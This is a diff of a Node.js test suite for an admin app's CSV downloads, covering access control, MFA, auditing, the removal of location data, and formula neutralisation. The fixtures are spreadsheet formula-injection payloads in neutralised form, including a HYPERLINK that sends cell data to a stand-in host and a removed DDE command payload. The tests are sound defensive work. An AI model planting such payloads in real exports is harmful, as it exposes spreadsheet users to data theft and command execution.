@@ -1,7 +1,10 @@
-// CRM CSV exports (§9.4 "Export CSV", §21.1 #4 and #9): the writer (RFC 4180, UTF-8 with
-// a BOM, formulas neutralized, streamed from a cursor), and the three downloads: admin
-// only, MFA re-checked after 15 minutes, limited by the CRM filter, and audited as
-// crm.export_csv with the filter and the row count.
+// CSV downloads (§9.4 "Export CSV", §21.1 #4 and #9; brief 2.9 moved them to Data →
+// Download a spreadsheet): the writer (RFC 4180, UTF-8 with a BOM, formulas neutralized,
+// streamed from a cursor), and the four downloads at /admin/data/download/:kind: admin
+// only, MFA re-checked after 15 minutes, inquiries and field entries limited to the
+// Data page's period, nothing staff-only about places or people in any file, and
+// audited (crm.export_csv for inquiries and contacts, data.export_csv for the others)
+// with the period and the row count before the first byte.
 
 import { test, describe, before } from 'node:test';
 import assert from 'node:assert/strict';
@@ -88,8 +91,8 @@ function download(who, path) {
   return request.post(path).set('Cookie', who.cookie).set('X-CSRF-Token', who.csrf).buffer(true).parse(bytes);
 }
 
-async function exportAudits() {
-  return db('audit_log').where({ action: 'crm.export_csv' }).orderBy('id');
+async function exportAudits(action = 'crm.export_csv') {
+  return db('audit_log').where({ action }).orderBy('id');
 }
 
 let seq = 0;
@@ -144,6 +147,50 @@ assert.equal(spam.status, 'spam');
 const admin = await session(['admin']);
 
 // ---------------------------------------------------------------------------------
+
+// ---------------------------------------------------------------------------------
+// Field entries and projects for the Data files
+
+async function fixtures() {
+  const [type] = await db('project_types').orderBy('id').limit(1).select('id');
+  const focus = await db('focus_areas').orderBy('id').first('id');
+  const province = await db('provinces').orderBy('id').first('id');
+  const [project] = await db('projects')
+    .insert({ slug: 'csv-water', name: 'Csv Water', project_type_id: type.id, focus_area_id: focus.id, province_id: province.id, area_label: 'Auki area', status: 'active', start_date: '2026-01-05', is_published: true })
+    .returning('id');
+  const field = await signedInCookie(['field']);
+  const reviewer = await signedInCookie(['admin']);
+  const [metric] = await db('metric_definitions').insert({ key: 'csv_people_served', unit: 'people', value_type: 'integer', aggregation: 'sum', period: 'all_time', is_public: false }).returning('id');
+  const [v] = await db('metric_definition_versions').insert({ metric_definition_id: metric.id, version_no: 1, label: 'People served', definition_text: 'People.', dedupe_rule_text: 'Once.' }).returning('id');
+  await db('metric_definitions').where({ id: metric.id }).update({ published_version_id: v.id, draft_version_id: v.id });
+  const today = (await crm.crmClock()).today; // the staff day, as the Data period counts
+  const entry = (status, entryType = 'people_served', extra = {}) => ({
+    project_id: project.id,
+    entry_type: entryType,
+    submitted_by: field.id,
+    device_created_at: new Date(),
+    visit_date: today,
+    gps_status: 'captured',
+    gps_lat: -8.7712,
+    gps_lon: 160.7034,
+    gps_accuracy_m: 5,
+    status,
+    reviewed_by: status === 'pending_review' ? null : reviewer.id,
+    reviewed_at: status === 'pending_review' ? null : new Date(),
+    review_comment: status === 'needs_changes' ? 'Please add the count.' : null,
+    client_app_version: 'test',
+    note: entryType === 'story' ? 'A story about Mary.' : '=1+1 note',
+    ...extra,
+  });
+  const [approved] = await db('field_reports').insert(entry('approved')).returning('id');
+  await db('field_reports').insert([entry('approved', 'story'), entry('pending_review')]);
+  await db('field_metric_values').insert({ report_id: approved.id, metric_definition_id: metric.id, value: 42 });
+  return { projectId: project.id, approvedId: approved.id, today };
+}
+const fx = await fixtures();
+
+// A staff reply to the contacted funder's inquiry.
+await db('crm_notes').insert({ record_id: contacted.recordId, inquiry_id: contacted.inquiryId, kind: 'email_out', body: 'Thank you, we will be in touch.' });
 
 describe('the CSV writer (services/csv.js)', () => {
   test('cells that start like a formula get a leading apostrophe (=, +, -, @, tab, CR)', () => {
@@ -216,43 +263,50 @@ describe('the CSV writer (services/csv.js)', () => {
   });
 });
 
-describe('who can export (§4: admin only)', () => {
-  for (const roles of [['viewer'], ['editor'], ['editor', 'viewer']]) {
-    test(`${roles.join(' + ')}: the download is refused (403) and nothing is audited`, async () => {
+const KINDS = ['inquiries', 'contacts', 'entries', 'projects'];
+
+describe('who can download (admin only)', () => {
+  for (const roles of [['viewer'], ['editor']]) {
+    test(`${roles.join(' + ')}: every download and confirmation page is refused, nothing audited`, async () => {
       const who = await session(roles);
-      const before = (await exportAudits()).length;
-      for (const kind of ['records', 'contacts', 'inquiries']) {
-        const res = await download(who, `/admin/crm/export/${kind}`);
+      const before = (await exportAudits()).length + (await exportAudits('data.export_csv')).length;
+      for (const kind of KINDS) {
+        const res = await download(who, `/admin/data/download/${kind}?range=3m`);
         assert.equal(res.status, 403, kind);
         assert.doesNotMatch(String(res.headers['content-type']), /text\/csv/);
+        await request.get(`/admin/data/download/${kind}`).set('Cookie', who.cookie).expect(403);
       }
-      assert.equal((await exportAudits()).length, before);
-    });
-
-    test(`${roles.join(' + ')}: the confirmation page is refused (403)`, async () => {
-      const who = await session(roles);
-      await request.get('/admin/crm/export/records').set('Cookie', who.cookie).expect(403);
+      assert.equal((await exportAudits()).length + (await exportAudits('data.export_csv')).length, before);
     });
   }
 
   test('a field-only account is refused', async () => {
     const who = await session(['field']);
-    const res = await download(who, '/admin/crm/export/records');
-    assert.equal(res.status, 403);
+    assert.equal((await download(who, '/admin/data/download/inquiries')).status, 403);
   });
 
   test('visitors are sent to sign in', async () => {
-    const res = await request.get('/admin/crm/export/records?status=new').expect(303);
-    assert.equal(res.headers.location, `/login?next=${encodeURIComponent('/admin/crm/export/records?status=new')}`);
+    const res = await request.get('/admin/data/download/inquiries?range=30d').expect(303);
+    assert.equal(res.headers.location, `/login?next=${encodeURIComponent('/admin/data/download/inquiries?range=30d')}`);
   });
 
   test('the download needs the CSRF token', async () => {
-    await request.post('/admin/crm/export/records').set('Cookie', admin.cookie).expect(403);
+    await request.post('/admin/data/download/inquiries').set('Cookie', admin.cookie).expect(403);
   });
 
-  test('an unknown export is a 404', async () => {
-    const res = await download(admin, '/admin/crm/export/notes');
-    assert.equal(res.status, 404);
+  test('an unknown download is a 404', async () => {
+    assert.equal((await download(admin, '/admin/data/download/notes')).status, 404);
+    await request.get('/admin/data/download/notes').set('Cookie', admin.cookie).expect(404);
+  });
+
+  // SC-4: the kind was looked up on a plain object, so Object.prototype's names found a
+  // function that never called next (the request hung) or threw (500).
+  test('a kind named after an Object.prototype member is a 404, never a hang or a 500', async () => {
+    for (const kind of ['constructor', 'toString', '__proto__', 'valueOf', 'hasOwnProperty', 'isPrototypeOf']) {
+      const page = await request.get(`/admin/data/download/${kind}`).set('Cookie', admin.cookie).timeout(5000);
+      assert.equal(page.status, 404, `GET ${kind}`);
+      assert.equal((await download(admin, `/admin/data/download/${kind}`)).status, 404, `POST ${kind}`);
+    }
   });
 });
 
@@ -262,215 +316,142 @@ describe('the MFA re-check (§9.4, §15)', () => {
     await staleMfa(who.id);
     const before = (await exportAudits()).length;
     const res = await request
-      .post('/admin/crm/export/records?status=contacted')
+      .post('/admin/data/download/inquiries?range=3m')
       .set('Cookie', who.cookie)
       .set('X-CSRF-Token', who.csrf)
       .set('Host', '127.0.0.1')
-      .set('Referer', 'http://127.0.0.1/admin/crm?status=contacted')
+      .set('Referer', 'http://127.0.0.1/admin/data/download/inquiries?range=3m')
       .expect(303);
-    assert.equal(res.headers.location, `/mfa?next=${encodeURIComponent('/admin/crm?status=contacted')}`);
+    assert.equal(res.headers.location, `/mfa?next=${encodeURIComponent('/admin/data/download/inquiries?range=3m')}`);
     assert.equal((await exportAudits()).length, before, 'nothing exported, nothing audited');
   });
 
   test('a stale check sends the confirmation page through /mfa and back', async () => {
     const who = await session(['admin']);
     await staleMfa(who.id);
-    const res = await request.get('/admin/crm/export/inquiries?awaiting=1').set('Cookie', who.cookie).expect(303);
-    assert.equal(res.headers.location, `/mfa?next=${encodeURIComponent('/admin/crm/export/inquiries?awaiting=1')}`);
+    const res = await request.get('/admin/data/download/entries?range=year').set('Cookie', who.cookie).expect(303);
+    assert.equal(res.headers.location, `/mfa?next=${encodeURIComponent('/admin/data/download/entries?range=year')}`);
   });
 });
 
-describe('the three files', () => {
-  let records;
-  let contacts;
-  let inquiries;
-  before(async () => {
-    const get = async (kind) => {
-      const res = await download(admin, `/admin/crm/export/${kind}`);
-      assert.equal(res.status, 200, `${kind}: ${res.status}`);
-      assert.match(res.headers['content-type'], /^text\/csv; charset=utf-8/);
-      assert.match(res.headers['content-disposition'], new RegExp(`^attachment; filename="srca-crm-${kind}-\\d{4}-\\d{2}-\\d{2}\\.csv"$`));
-      assert.match(res.headers['cache-control'], /no-store/);
-      return readFile(res);
-    };
-    records = await get('records');
-    contacts = await get('contacts');
-    inquiries = await get('inquiries');
+async function file(kind, range = '3m') {
+  const res = await download(admin, `/admin/data/download/${kind}?range=${range}`);
+  assert.equal(res.status, 200, `${kind}: ${res.status}`);
+  assert.match(res.headers['content-type'], /^text\/csv; charset=utf-8/);
+  assert.match(res.headers['content-disposition'], new RegExp(`^attachment; filename="srca-${kind}-[a-z0-9-]*\\d{4}-\\d{2}-\\d{2}\\.csv"$`));
+  assert.match(res.headers['cache-control'], /no-store/);
+  return readFile(res);
+}
+
+describe('inquiries', () => {
+  test('the period decides which messages are in it; suspected spam never is', async () => {
+    const three = await file('inquiries', '3m');
+    const ids = three.rows.map((r) => Number(r['Inquiry number']));
+    for (const i of [formulaDonor, formulaBusiness, contacted]) assert.ok(ids.includes(i.inquiryId), `inquiry ${i.inquiryId} in the 3-month file`);
+    assert.ok(!ids.includes(spam.inquiryId), 'no suspected spam');
+    const thirty = await file('inquiries', '30d');
+    const ids30 = thirty.rows.map((r) => Number(r['Inquiry number']));
+    assert.ok(!ids30.includes(formulaDonor.inquiryId), 'the 42-day-old message is outside the last 30 days');
+    assert.ok(ids30.includes(contacted.inquiryId));
   });
 
-  test('every record, contact and inquiry except suspected spam', () => {
-    const recordIds = records.rows.map((r) => Number(r['Record number'])).sort();
-    assert.deepEqual(recordIds, [formulaDonor.recordId, formulaBusiness.recordId, contacted.recordId].sort());
-    assert.equal(contacts.rows.length, 3);
-    assert.deepEqual(inquiries.rows.map((r) => Number(r['Inquiry number'])).sort(), [formulaDonor.inquiryId, formulaBusiness.inquiryId, contacted.inquiryId].sort());
-    assert.ok(!records.rows.some((r) => r.Name === 'Spam Bot'));
+  test('columns: replies and contact status in, IP and spam out; formulas neutralized; the reply limit', async () => {
+    const { header, rows } = await file('inquiries', '3m');
+    assert.ok(header.includes('Staff replies'));
+    assert.ok(header.includes('Contact status'));
+    for (const h of header) assert.doesNotMatch(h, /ip|spam|hash/i, h);
+    const byId = Object.fromEntries(rows.map((r) => [Number(r['Inquiry number']), r]));
+    assert.equal(byId[contacted.inquiryId]['Staff replies'], 'Thank you, we will be in touch.');
+    assert.equal(byId[contacted.inquiryId]['Contact status'], 'Contacted');
+    assert.equal(byId[formulaDonor.inquiryId].From, `'=HYPERLINK("https://evil.example/?"&A2,"Click")`);
+    assert.equal(byId[formulaDonor.inquiryId]['Waiting too long for a reply'], 'Yes');
+    assert.equal(byId[formulaBusiness.inquiryId]['Waiting too long for a reply'], 'No');
   });
 
-  test('no cell a visitor typed can start a formula', () => {
-    const triggers = ['=', '+', '-', '@', '\t', '\r'];
-    for (const file of [records, contacts, inquiries]) {
-      for (const row of file.rows) {
-        for (const [heading, value] of Object.entries(row)) {
-          assert.ok(!triggers.includes(value[0]), `${heading}: ${JSON.stringify(value)}`);
-          // Nor right after a ";" or a line break, where a ";" spreadsheet starts a cell.
-          assert.doesNotMatch(value, /[;\r\n][=+\-@\t]/, `${heading}: ${JSON.stringify(value)}`);
-        }
-      }
-    }
-    const donor = records.rows.find((r) => Number(r['Record number']) === formulaDonor.recordId);
-    assert.equal(donor.Name, `'=HYPERLINK("https://evil.example/?"&A2,"Click")`);
-    assert.equal(donor['Main contact phone'], "'+677 7412345");
-    const business = records.rows.find((r) => Number(r['Record number']) === formulaBusiness.recordId);
-    assert.equal(business.Name, "'+SUM(1,2)");
-    const role = contacts.rows.find((r) => Number(r['Record number']) === formulaBusiness.recordId);
-    assert.equal(role.Name, "'@SUM(1+1)");
-    assert.equal(role['Role or title'], "'-Owner");
-    const messages = Object.fromEntries(inquiries.rows.map((r) => [Number(r['Inquiry number']), r.Message]));
-    assert.equal(messages[formulaDonor.inquiryId], "'\t=cmd|' /C calc'!A0");
-    // The line break stays inside one cell.
-    assert.equal(messages[formulaBusiness.inquiryId], `'\r'=1+1\r\nsecond line, with a comma and "quotes"`);
-    assert.equal(messages[contacted.inquiryId], "We fund water projects.\n'-Rain tanks;'@SUM(1)");
-    const funder = records.rows.find((r) => Number(r['Record number']) === contacted.recordId);
-    assert.equal(funder.Name, "Water Trust Test;'=HYPERLINK(CHAR(104)&B2)");
-    assert.equal(inquiries.rows.find((r) => Number(r['Inquiry number']) === formulaBusiness.inquiryId)['Organization and role'], "'+SUM(1,2), -Owner");
-  });
-
-  test('plain-language columns: status words, Yes/No, the overdue flag', () => {
-    const funder = records.rows.find((r) => Number(r['Record number']) === contacted.recordId);
-    assert.equal(funder.Status, 'Contacted');
-    assert.equal(funder.Type, 'Funder');
-    assert.equal(funder['Person or organization'], 'Organization');
-    assert.equal(funder['Areas of work they asked about'], 'Basic human needs');
-    assert.equal(funder['Waiting too long for a reply'], 'No');
-    assert.equal(funder.Example, 'No');
-    assert.match(funder['Last activity'], /^\d{4}-\d{2}-\d{2} \d{2}:\d{2}$/);
-    const donor = records.rows.find((r) => Number(r['Record number']) === formulaDonor.recordId);
-    assert.equal(donor['Waiting too long for a reply'], 'Yes');
-    assert.ok(!inquiries.header.some((h) => /ip/i.test(h) && /hash/i.test(h)), 'no hashed IP column');
-  });
-});
-
-describe('the current filter is respected', () => {
-  test('status: only that status, in all three files', async () => {
-    const files = {};
-    for (const kind of ['records', 'contacts', 'inquiries']) {
-      const res = await download(admin, `/admin/crm/export/${kind}?status=contacted`);
-      assert.equal(res.status, 200);
-      files[kind] = readFile(res).rows;
-    }
-    assert.deepEqual(files.records.map((r) => Number(r['Record number'])), [contacted.recordId]);
-    assert.deepEqual(files.contacts.map((r) => Number(r['Record number'])), [contacted.recordId]);
-    assert.deepEqual(files.inquiries.map((r) => Number(r['Inquiry number'])), [contacted.inquiryId]);
-  });
-
-  test('awaiting response only: the inquiry past the limit', async () => {
-    const res = await download(admin, '/admin/crm/export/inquiries?awaiting=1');
-    assert.deepEqual(readFile(res).rows.map((r) => Number(r['Inquiry number'])), [formulaDonor.inquiryId]);
-  });
-
-  test('type, pillar, search and owner', async () => {
-    const ids = async (qs) => readFile(await download(admin, `/admin/crm/export/records?${qs}`)).rows.map((r) => Number(r['Record number']));
-    assert.deepEqual(await ids('type=business'), [formulaBusiness.recordId]);
-    assert.deepEqual(await ids('pillar=jobs'), [formulaBusiness.recordId]);
-    assert.deepEqual(await ids('q=water+trust'), [contacted.recordId]);
-    assert.deepEqual(await ids('q=%25'), [], 'a % in the search text is matched literally');
-    await db('crm_records').where({ id: formulaBusiness.recordId }).update({ owner_id: admin.id });
-    assert.deepEqual(await ids('owner=me'), [formulaBusiness.recordId]);
-    assert.deepEqual((await ids('owner=none')).sort(), [formulaDonor.recordId, contacted.recordId].sort());
-    await db('crm_records').where({ id: formulaBusiness.recordId }).update({ owner_id: null });
-  });
-
-  test('date range: inquiries received in it', async () => {
-    const old = new Date(Date.now() - 42 * 24 * 3600 * 1000);
-    const day = (d) => d.toISOString().slice(0, 10);
-    const from = day(new Date(old.getTime() - 3 * 24 * 3600 * 1000));
-    const to = day(new Date(old.getTime() + 3 * 24 * 3600 * 1000));
-    const res = await download(admin, `/admin/crm/export/inquiries?from=${from}&to=${to}`);
-    assert.deepEqual(readFile(res).rows.map((r) => Number(r['Inquiry number'])), [formulaDonor.inquiryId]);
-  });
-
-  test('the Spam filter exports suspected spam only', async () => {
-    const res = await download(admin, '/admin/crm/export/inquiries?spam=1');
-    const rows = readFile(res).rows;
-    assert.deepEqual(rows.map((r) => Number(r['Inquiry number'])), [spam.inquiryId]);
-    assert.equal(rows[0]['Suspected spam'], 'Yes');
-    assert.equal(rows[0]['Why it looks like spam'], crm.spamReasonForStaff(spamReasonText('honeypot')), 'the sentence the record page shows');
-    assert.doesNotMatch(rows[0]['Why it looks like spam'], /^honeypot:/, 'not the stored rule name');
-  });
-
-  test('the Records file holds exactly the rows the CRM list shows (crm.listRecords)', async () => {
-    await db('crm_records').where({ id: formulaDonor.recordId }).update({ owner_id: admin.id });
-    for (const qs of ['', 'status=contacted', 'awaiting=1', 'owner=me', 'pillar=education', 'q=sum', 'type=funder&status=new']) {
-      const list = await crm.listRecords(Object.fromEntries(new URLSearchParams(qs)), { user: { id: admin.id } });
-      const file = readFile(await download(admin, `/admin/crm/export/records${qs ? `?${qs}` : ''}`)).rows.map((r) => Number(r['Record number']));
-      assert.deepEqual(file, list.rows.map((r) => r.id), `filter "${qs}": same rows, same order`);
-    }
-    await db('crm_records').where({ id: formulaDonor.recordId }).update({ owner_id: null });
-  });
-
-  test('values that do not parse are dropped, as on the CRM list', async () => {
-    const res = await download(admin, '/admin/crm/export/records?status=bogus&owner=abc&from=yesterday');
-    assert.equal(readFile(res).rows.length, 3);
-  });
-});
-
-describe('the audit entry (§9.4, §15)', () => {
-  test('crm.export_csv with the filter and the row count, by the admin', async () => {
+  test('audited as crm.export_csv with the period and the row count', async () => {
     const before = (await exportAudits()).length;
-    const res = await download(admin, '/admin/crm/export/contacts?status=contacted&q=water');
-    assert.equal(res.status, 200);
-    const rows = await exportAudits();
-    assert.equal(rows.length, before + 1);
-    const entry = rows.at(-1);
-    assert.equal(entry.actor_user_id, admin.id);
-    assert.equal(entry.entity_type, 'crm_export');
-    assert.equal(entry.entity_id, 'contacts');
-    assert.equal(entry.after.export, 'contacts');
-    assert.equal(entry.after.filter.status, 'contacted');
-    assert.equal(entry.after.filter.q, 'water');
-    assert.equal(entry.after.filter.spam, false);
-    assert.equal(entry.after.rowCount, readFile(res).rows.length);
-    assert.equal(entry.after.rowCount, 1);
-    assert.ok(entry.request_id, 'tied to the request');
+    const { rows } = await file('inquiries', '3m');
+    const audits = await exportAudits();
+    assert.equal(audits.length, before + 1);
+    const last = audits.at(-1);
+    assert.equal(last.entity_type, 'crm_export');
+    assert.equal(last.entity_id, 'inquiries');
+    assert.deepEqual(last.after, { export: 'inquiries', range: '3m', rowCount: rows.length });
   });
 });
 
-describe('"waiting too long" is the shared business-day rule (services/holidays.js)', () => {
-  test('an unanswered inquiry just before the cut-off is overdue, just after is not', async () => {
-    const { responseOverdueCutoff } = await import('../../src/services/holidays.js');
-    const { submittedBefore } = await responseOverdueCutoff();
-    const late = await inquiry({ name: 'Just late', message: 'Received a minute before the cut-off.' });
-    const onTime = await inquiry({ name: 'Just in time', message: 'Received a minute after the cut-off.' });
-    await db('inquiries').where({ id: late.inquiryId }).update({ submitted_at: new Date(submittedBefore.getTime() - 60_000) });
-    await db('inquiries').where({ id: onTime.inquiryId }).update({ submitted_at: new Date(submittedBefore.getTime() + 60_000) });
-    const ids = readFile(await download(admin, '/admin/crm/export/inquiries?awaiting=1')).rows.map((r) => Number(r['Inquiry number']));
-    assert.ok(ids.includes(late.inquiryId), 'just before the cut-off: overdue');
-    assert.ok(!ids.includes(onTime.inquiryId), 'just after the cut-off: still in time');
-    // A logged call or reply (first_staff_response_at) clears it.
-    await db('inquiries').where({ id: late.inquiryId }).update({ first_staff_response_at: db.fn.now() });
-    const after = readFile(await download(admin, '/admin/crm/export/inquiries?awaiting=1')).rows.map((r) => Number(r['Inquiry number']));
-    assert.ok(!after.includes(late.inquiryId), 'answered: no longer overdue');
+describe('contacts', () => {
+  test('one row per contact, the main email first; audited as crm.export_csv', async () => {
+    // A contact staff added by hand, with no message yet: it is a real contact.
+    const [byHand] = await db('crm_records').insert({ display_name: 'Added By Hand', record_kind: 'organization', relationship_type: 'donor', country_code: 'US', created_at: db.raw("now() - interval '1 day'") }).returning('id');
+    const { header, rows } = await file('contacts');
+    const records = await db('crm_records').count({ n: '*' }).first();
+    assert.equal(rows.length, Number(records.n) - 1, 'every contact but the one only spam made');
+    assert.ok(!rows.some((r) => Number(r['Contact number']) === spam.recordId), 'a contact only suspected spam made is left out');
+    assert.ok(!rows.some((r) => /Spam Bot|spam-/.test(`${r.Name} ${r['Main email']}`)));
+    assert.ok(rows.some((r) => Number(r['Contact number']) === byHand.id), 'a contact added by hand stays');
+    assert.ok(header.includes('Main email') && header.includes('Other emails'));
+    const funder = rows.find((r) => Number(r['Contact number']) === contacted.recordId);
+    assert.match(funder['Main email'], /@example\.org$/);
+    assert.equal(funder.Status, 'Contacted');
+    assert.deepEqual((await exportAudits()).at(-1).after, { export: 'contacts', range: 'all', rowCount: rows.length });
   });
 });
 
-describe('the confirmation page (§9.4 "a confirmation dialog states the row count")', () => {
-  test('states the count and the filter, and its button downloads that file', async () => {
-    const page = await request.get('/admin/crm/export/records?status=contacted&page=2').set('Cookie', admin.cookie).expect(200);
-    assert.match(page.text, /The file will have 1 record\./);
-    assert.match(page.text, /Filter: status Contacted\./);
-    const form = /<form method="post" action="([^"]+)">([\s\S]*?)<\/form>/.exec(page.text);
-    assert.ok(form, 'a form to download with');
-    const action = form[1].replace(/&amp;/g, '&');
-    assert.equal(action, '/admin/crm/export/records?status=contacted');
-    // The download leaves the person on this page, so the way back names the list.
-    assert.match(form[2], /<a class="button" href="\/admin\/crm\?status=contacted">Back to the CRM list<\/a>/);
-    const token = /name="_csrf" value="([^"]+)"/.exec(form[2])[1];
-    const res = await request.post(action).set('Cookie', admin.cookie).type('form').send({ _csrf: token }).buffer(true).parse(bytes).expect(200);
-    assert.deepEqual(readFile(res).rows.map((r) => Number(r['Record number'])), [contacted.recordId]);
+describe('field entries', () => {
+  test('approved entries only, no stories, one column per indicator, nothing about places or people', async () => {
+    const { header, rows } = await file('entries', '30d');
+    assert.equal(rows.length, 1);
+    assert.equal(rows[0]['Entry number'], fx.approvedId);
+    assert.equal(rows[0]['People served (people)'], '42');
+    assert.equal(rows[0].Notes, "'=1+1 note");
+    for (const h of header) assert.doesNotMatch(h, /gps|latitude|longitude|about|comment/i, h);
+    assert.doesNotMatch(rows.map((r) => Object.values(r).join(',')).join('\n'), /-8\.77|160\.70|Mary/);
+    const last = (await exportAudits('data.export_csv')).at(-1);
+    assert.equal(last.entity_type, 'data_export');
+    assert.deepEqual(last.after, { export: 'entries', range: '30d', rowCount: 1 });
+  });
+});
+
+describe('projects', () => {
+  test('every project with its progress and results, and never an exact place', async () => {
+    const { header, rows } = await file('projects');
+    const all = await db('projects').count({ n: '*' }).first();
+    assert.equal(rows.length, Number(all.n));
+    for (const h of header) assert.doesNotMatch(h, /address|exact|latitude|longitude|gps/i, h);
+    const p = rows.find((r) => Number(r['Project number']) === fx.projectId);
+    assert.equal(p.Place, 'Auki area');
+    assert.equal(p['Approved entries'], '2');
+    assert.equal(p['Entries waiting for review'], '1');
+    assert.equal(p['People served (people)'], '42');
+    assert.match(p.Progress, /^Ongoing since 2026$|of/);
+    assert.deepEqual((await exportAudits('data.export_csv')).at(-1).after, { export: 'projects', range: 'all', rowCount: rows.length });
+  });
+});
+
+describe('the confirmation page', () => {
+  test('says how many rows, which period, and posts back with the period', async () => {
+    const res = await request.get('/admin/data/download/inquiries?range=3m').set('Cookie', admin.cookie).expect(200);
+    assert.match(res.text, /The file will have \d+ inquir(y|ies)\./);
+    assert.match(res.text, /received in the last 3 months/);
+    assert.match(res.text, /action="\/admin\/data\/download\/inquiries\?range=3m"/);
+    assert.match(res.text, /Suspected spam is left out/);
+    assert.match(res.text, /href="\/admin\/data\?range=3m#downloads"/);
+    assert.doesNotMatch(res.text, /\sstyle=/);
   });
 
-  test('an empty result says the file will only have headings', async () => {
-    const page = await request.get('/admin/crm/export/inquiries?type=university').set('Cookie', admin.cookie).expect(200);
-    assert.match(page.text, /No inquiries match this filter/);
+  test('an empty file says it will only have column headings', async () => {
+    await db('field_reports').where({ id: fx.approvedId }).update({ visit_date: '2020-01-01' });
+    try {
+      const res = await request.get('/admin/data/download/entries?range=30d').set('Cookie', admin.cookie).expect(200);
+      assert.match(res.text, /only have column headings/);
+    } finally {
+      await db('field_reports').where({ id: fx.approvedId }).update({ visit_date: fx.today });
+    }
+  });
+
+  test('a bad period is the default (last 3 months)', async () => {
+    const res = await request.get('/admin/data/download/inquiries?range=forever').set('Cookie', admin.cookie).expect(200);
+    assert.match(res.text, /\?range=3m"/);
   });
 });
